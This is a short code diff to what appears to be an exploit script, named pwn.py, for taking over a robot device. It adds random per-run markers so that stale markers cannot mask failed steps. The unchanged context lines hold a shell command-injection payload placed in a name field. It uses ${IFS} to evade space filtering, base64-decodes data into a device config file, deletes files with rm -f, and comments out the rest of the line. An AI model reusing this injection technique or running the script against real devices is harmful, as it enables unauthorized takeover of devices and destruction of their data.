@@ -34,6 +34,7 @@ import base64
 import io
 import json
 import os
+import random
 import re
 import socket
 import subprocess
@@ -272,6 +273,13 @@ def main():
                "|base64${{IFS}}-d>/userdata/cfg/music_cfg;"
                "rm${{IFS}}-f${{IFS}}/userdata/cfg/music/k*;#", "==K6=="),
     ]
+    # unique per-run markers: voice.conf persists across runs, so a stale
+    # marker from a previous fire would satisfy the check and mask failures
+    rid = format(random.getrandbits(16), "04x")
+    steps = [(tag, name.replace("==K", f"==K{rid}"),
+              marker.replace("==K", f"==K{rid}"))
+             for tag, name, marker in steps]
+
     for tag, name, marker in steps:
         if not rb.step(tag, name, marker):
             print(f"[{tag}] FAILED — robot may be in a weird state; re-run pwn.py")
